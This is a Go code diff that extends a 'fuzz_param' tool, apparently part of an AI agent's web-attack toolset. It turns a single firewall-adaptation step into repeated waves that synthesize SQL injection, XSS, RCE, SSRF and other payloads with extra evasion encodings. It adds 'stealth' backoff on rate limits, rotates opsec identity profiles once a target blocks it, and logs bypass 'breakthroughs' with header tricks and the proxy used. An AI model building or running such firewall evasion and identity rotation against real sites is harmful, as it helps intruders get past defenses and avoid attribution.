@@ -2949,9 +2949,22 @@ func (t *ToolSet) fuzzParam() actool.CoreTool {
 			}
 
 			anomalies := []Anomaly{}
-			wafAdapted := false
-			adaptiveAdded := 0
+			capProf := EffectiveCapabilityProfile(t.taskID)
+			maxWAFWaves := capProf.FuzzParamWaves
+			if maxWAFWaves <= 0 {
+				maxWAFWaves = 1
+			}
+			waveBudget := capProf.FuzzParamWaveSize
+			if waveBudget <= 0 {
+				waveBudget = 96
+			}
+			maxRateRetries := capProf.FuzzParamRateRetries
+			if maxRateRetries <= 0 {
+				maxRateRetries = 1
+			}
+			wafWavesUsed := 0
 			lastBypassTrigger := ""
+			rateRetriesByKey := map[string]int{}
 
 			for idx := 0; idx < len(mutations); idx++ {
 				p := mutations[idx]
@@ -3087,17 +3100,38 @@ func (t *ToolSet) fuzzParam() actool.CoreTool {
 				bodyStr := strings.ToLower(rawBody)
 
 				if resp.StatusCode == 429 {
+					fHost := extractHostFromRawURL(targetURL)
 					tb.RecordAttemptOutcome(AttemptOutcome{
-						Host:            extractHostFromRawURL(targetURL),
+						Host:            fHost,
 						EndpointPattern: targetURL,
 						ToolName:        "fuzz_param",
 						Class:           FailRateLimited,
 						Success:         false,
 						ErrorSample:     fmt.Sprintf("HTTP 429 on %s", args.ParamName),
 					})
-					time.Sleep(250 * time.Millisecond)
-				} else if (resp.StatusCode == 403 || resp.StatusCode == 406) && !wafAdapted && baseStatus != 403 && baseStatus != 406 {
-					wafAdapted = true
+					waitMs := 350 * (1 << min(rateRetriesByKey[payloadDesc], 4))
+					if capProf.StealthBackoffMinMs > waitMs {
+						waitMs = capProf.StealthBackoffMinMs
+					}
+					maxBackoff := capProf.ValidatorBackoffMaxMs
+					if capProf.StealthBackoffMaxMs > maxBackoff {
+						maxBackoff = capProf.StealthBackoffMaxMs
+					}
+					if maxBackoff >= 1000 && waitMs > maxBackoff {
+						waitMs = maxBackoff
+					}
+					select {
+					case <-ctx.Done():
+					case <-time.After(time.Duration(waitMs) * time.Millisecond):
+					}
+					if rateRetriesByKey[payloadDesc] < maxRateRetries {
+						rateRetriesByKey[payloadDesc]++
+						mutations = append(mutations, p)
+						continue
+					}
+				} else if (resp.StatusCode == 403 || resp.StatusCode == 406) && wafWavesUsed < maxWAFWaves && baseStatus != 403 && baseStatus != 406 {
+					wafWavesUsed++
+					waveAdded := 0
 					hdrMap := map[string]string{}
 					for hk, hv := range respHeaders {
 						if len(hv) > 0 {
@@ -3106,45 +3140,55 @@ func (t *ToolSet) fuzzParam() actool.CoreTool {
 					}
 					fc := ClassifyFailure(resp.StatusCode, hdrMap, rawBody)
 					lastBypassTrigger = fc.WAFVendor
+					fHost := extractHostFromRawURL(targetURL)
 					tb.RecordAttemptOutcome(AttemptOutcome{
-						Host:            extractHostFromRawURL(targetURL),
+						Host:            fHost,
 						WAFVendor:       fc.WAFVendor,
 						EndpointPattern: targetURL,
 						ToolName:        "fuzz_param",
 						Class:           fc.Class,
 						Success:         false,
 						Technique:       payloadDesc,
+						ContentType:     req.Header.Get("Content-Type"),
+						IdentityProfile: opsec.ActiveProfileForTarget(t.taskID, fHost).ID,
 						ErrorSample:     fmt.Sprintf("HTTP %d (%s)", resp.StatusCode, fc.WAFVendor),
 					})
+					if wafWavesUsed >= 2 {
+						_ = opsec.RotateTargetProfile(t.taskID, fHost)
+					}
+					vendor := fc.WAFVendor
+					if wafWavesUsed > 3 && vendor != "generic" {
+						vendor = "generic"
+					}
 					for _, cls := range []string{"sqli", "xss", "rce", "traversal", "ssrf", "deserialization", "prototype_pollution", "crlf"} {
 						for _, cand := range payload.SynthesizeAdaptivePayloads(payload.AdaptiveSpec{
 							VulnClass: cls,
-							WAFVendor: fc.WAFVendor,
+							WAFVendor: vendor,
 							StackHint: stackHint,
 							BaseValue: args.BaseValue,
 						}) {
-							if adaptiveAdded >= 96 {
+							if waveAdded >= waveBudget {
 								break
 							}
 							if !seenAdaptive[cand.Payload] {
 								seenAdaptive[cand.Payload] = true
 								mutations = append(mutations, cand.Payload)
-								adaptiveAdded++
+								waveAdded++
 							}
-							for _, enc := range []string{"double_url", "chunked_comment", "unicode_fullwidth"} {
-								if adaptiveAdded >= 96 {
+							for _, enc := range []string{"double_url", "chunked_comment", "unicode_fullwidth", "html_entity_dec", "url_case_mix"} {
+								if waveAdded >= waveBudget {
 									break
 								}
 								encP := payload.TransformWebPayload(cand.Payload, enc)
 								if encP != "" && !seenAdaptive[encP] {
 									seenAdaptive[encP] = true
 									mutations = append(mutations, encP)
-									adaptiveAdded++
+									waveAdded++
 								}
 							}
 						}
 					}
-				} else if wafAdapted && resp.StatusCode >= 200 && resp.StatusCode < 300 && resp.StatusCode != 403 {
+				} else if wafWavesUsed > 0 && resp.StatusCode >= 200 && resp.StatusCode < 300 && resp.StatusCode != 403 {
 					hdrMap := map[string]string{}
 					for hk, hv := range respHeaders {
 						if len(hv) > 0 {
@@ -3153,7 +3197,14 @@ func (t *ToolSet) fuzzParam() actool.CoreTool {
 					}
 					if softFC := ClassifyFailure(resp.StatusCode, hdrMap, rawBody); softFC.Class == FailNone {
 						fHost := extractHostFromRawURL(targetURL)
-						tb.RecordBreakthrough(fHost, lastBypassTrigger, targetURL, "fuzz_param", payloadDesc, "", "", "", "", "")
+						hdrTrick := ""
+						for _, hk := range []string{"X-Original-URL", "X-Rewrite-URL", "X-Forwarded-For", "X-HTTP-Method-Override"} {
+							if v := req.Header.Get(hk); v != "" {
+								hdrTrick = hk + ": " + v
+								break
+							}
+						}
+						tb.RecordBreakthrough(fHost, lastBypassTrigger, targetURL, "fuzz_param", payloadDesc, "", req.Header.Get("Content-Type"), hdrTrick, t.egressProxy, opsec.ActiveProfileForTarget(t.taskID, fHost).ID)
 					} else {
 						tb.RecordFailure(softFC)
 					}
@@ -3281,7 +3332,7 @@ func (t *ToolSet) fuzzParam() actool.CoreTool {
 				"param_location":   paramIn,
 				"base_status":      baseStatus,
 				"stack_hint":       stackHint,
-				"waf_adapted":      wafAdapted,
+				"waf_adapted":      wafWavesUsed > 0,
 				"tested_mutations": len(mutations),
 				"anomalies_count":  len(anomalies),
 				"anomalies":        anomalies,
